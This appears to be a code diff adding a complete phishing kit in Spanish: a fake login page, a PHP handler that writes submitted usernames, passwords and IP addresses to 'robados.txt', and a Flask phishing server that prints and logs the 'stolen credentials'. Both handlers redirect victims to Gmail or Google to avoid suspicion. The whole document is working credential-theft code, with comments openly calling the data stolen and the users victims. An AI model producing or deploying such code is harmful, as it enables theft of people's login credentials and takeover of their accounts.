@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <title>Iniciar Sesión - Servicio Falso</title>
+    <style>
+        body { font-family: Arial, sans-serif; background-color: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { background-color: white; padding: 40px; border-radius: 8px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); text-align: center; width: 300px; }
+        h2 { color: #333; }
+        input[type="text"], input[type="password"] { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #ccc; border-radius: 4px; box-sizing: border-box; }
+        input[type="submit"] { background-color: #007bff; color: white; padding: 10px 20px; border: none; border-radius: 4px; cursor: pointer; width: 100%; }
+        input[type="submit"]:hover { background-color: #0056b3; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>Iniciar Sesión</h2>
+        <form action="guardar.php" method="post">
+            <input type="text" name="username" placeholder="Correo electrónico o teléfono" required>
+            <input type="password" name="password" placeholder="Contraseña" required>
+            <input type="submit" value="Iniciar sesión">
+        </form>
+    </div>
+</body>
+</html>
+<?php
+// El archivo donde se guardarán las credenciales robadas
+$file = 'robados.txt';
+
+// Obtenemos el nombre de usuario y la contraseña del formulario
+$username = $_POST['username'];
+$password = $_POST['password'];
+
+// Formateamos los datos para guardarlos
+$data_to_save = "Usuario: " . $username . " | Contraseña: " . $password . " | IP: " . $_SERVER['REMOTE_ADDR'] . " | Fecha: " . date("Y-m-d H:i:s") . "\n";
+
+// Abrimos el archivo, escribimos los datos y lo cerramos
+file_put_contents($file, $data_to_save, FILE_APPEND);
+
+// Redirigimos a la víctima a la página de login real para no levantar sospechas
+// Ejemplo: redirigir a Gmail
+header('Location: https://gmail.com');
+exit();
+?>
+from flask import Flask, request, redirect, url_for, render_template_string
+
+app = Flask(__name__)
+
+# HTML de la página de phishing (incrustado para simplicidad)
+PHISH_HTML = """
+<!DOCTYPE html>
+<html>
+<head><title>Login</title></head>
+<body style="font-family: sans-serif; text-align: center; margin-top: 50px;">
+    <h2>Por favor, inicia sesión</h2>
+    <form method="post" action="/login">
+        <input type="text" name="user" placeholder="Usuario" required><br><br>
+        <input type="password" name="pwd" placeholder="Contraseña" required><br><br>
+        <input type="submit" value="Entrar">
+    </form>
+</body>
+</html>
+"""
+
+@app.route('/')
+def index():
+    # Muestra la página de phishing
+    return render_template_string(PHISH_HTML)
+
+@app.route('/login', methods=['POST'])
+def login():
+    # Obtiene los datos del formulario
+    username = request.form['user']
+    password = request.form['pwd']
+    ip_address = request.remote_addr
+
+    # Imprime las credenciales robadas en la consola del servidor
+    print("--- ¡CREDENCIALES ROBADAS! ---")
+    print(f"Usuario: {username}")
+    print(f"Contraseña: {password}")
+    print(f"IP de la víctima: {ip_address}")
+    print("-----------------------------")
+
+    # Guarda en un archivo de log
+    with open("phished_log.txt", "a") as f:
+        f.write(f"Usuario: {username}, Contraseña: {password}, IP: {ip_address}\n")
+
+    # Redirige a una página legítima
+    return redirect("https://www.google.com")
+
+if __name__ == '__main__':
+    # Inicia el servidor en el puerto 5000
+    app.run(host='0.0.0.0', port=5000, debug=True)
